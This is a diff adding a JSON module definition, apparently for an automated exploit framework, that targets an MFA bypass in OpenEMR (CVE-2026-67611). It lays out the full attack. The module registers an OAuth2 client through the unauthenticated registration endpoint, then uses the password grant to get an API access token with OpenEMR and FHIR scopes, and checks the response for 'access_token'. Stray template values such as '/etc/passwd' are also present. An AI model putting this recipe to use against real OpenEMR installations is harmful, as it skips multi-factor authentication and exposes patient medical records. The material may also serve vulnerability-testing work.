@@ -1,0 +1,76 @@
+{
+    "cve": "CVE-2026-67611",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.2.1 OAuth2 Password Grant MFA Bypass",
+    "description": "Authentication bypass via OAuth2 password grant (CWE-308) in OpenEMR prior to 8.2.1 (CVE-2026-67611). An attacker with valid credentials can bypass multi-factor authentication by registering an OAuth2 client through the unauthenticated dynamic registration endpoint, then using the OAuth2 password grant to exchange credentials for an API access token. This skips the normal web login flow and any enforced MFA.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2026-08-03",
+    "poc_source": "nvd-advisory",
+    "poc_url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2026-67611",
+    "poc_path": "data/pocs/synth_cve_2026_67611.py",
+    "synthesized": true,
+    "references": [
+        [
+            "CVE",
+            "2026-67611"
+        ],
+        [
+            "CWE",
+            "308"
+        ],
+        [
+            "URL",
+            "https://jivasecurity.com/writeups/openemr-preauth-disclosure-password-grant"
+        ],
+        [
+            "URL",
+            "https://www.vulncheck.com/advisories/openemr-oauth2-password-grant-authentication-bypass-via-smart-configuration"
+        ]
+    ],
+    "vuln_class": "unknown",
+    "vuln_endpoint": "/oauth2/{{site}}/token",
+    "vuln_method": "POST",
+    "confirm_pattern": "access_token",
+    "fail_markers": [
+        "invalid_grant",
+        "invalid_client",
+        "unauthorized_client",
+        "access_denied",
+        "invalid_request"
+    ],
+    "default_username": "admin",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "/etc/passwd",
+    "target_uri": "/",
+    "vuln_params": {
+        "grant_type": "password",
+        "client_id": "{{client_id}}",
+        "username": "{{user}}",
+        "password": "{{password}}",
+        "scope": "openid api:oemr api:fhir"
+    },
+    "registration_endpoint": "/oauth2/{{site}}/registration",
+    "registration_method": "POST",
+    "registration_params": {
+        "application_type": "native",
+        "redirect_uris": [
+            "http://localhost"
+        ],
+        "client_name": "amender_test_client",
+        "token_endpoint_auth_method": "none",
+        "grant_types": [
+            "password"
+        ],
+        "scope": "openid api:oemr api:fhir"
+    },
+    "smart_config_endpoint": "/.well-known/smart-configuration",
+    "auth_endpoint": "",
+    "auth_method": "",
+    "auth_params": {},
+    "confirm_pattern_alt": "Bearer",
+    "login_path": "",
+    "login_params": {},
+    "_notes": "Authentication bypass via OAuth2 password grant. The vulnerability allows bypassing MFA by using the OAuth2 password grant flow instead of the normal web login. No traditional web auth needed - the PoC registers a dynamic OAuth2 client, then uses password grant to obtain access token directly. vuln_class set to unknown as auth_bypass is not in the standard list. Confirm by presence of access_token in response."
+}
